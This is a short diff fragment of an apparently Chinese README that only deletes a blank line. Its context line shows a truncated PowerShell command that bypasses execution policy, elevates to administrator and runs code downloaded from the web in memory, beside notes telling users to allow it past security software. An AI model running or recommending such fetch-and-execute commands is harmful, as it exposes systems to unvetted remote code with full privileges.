@@ -18,7 +18,6 @@ powershell -NoP -Ep Bypass -C "saps powershell -Verb RunAs -Ar 'iex((iwr https:/
 ```
 
 > 该方式不落盘，直接在内存中执行，并以管理员身份启动。
-> 
 > 可能被安全软件拦截，按提示放行即可。
 
 ## 系统要求
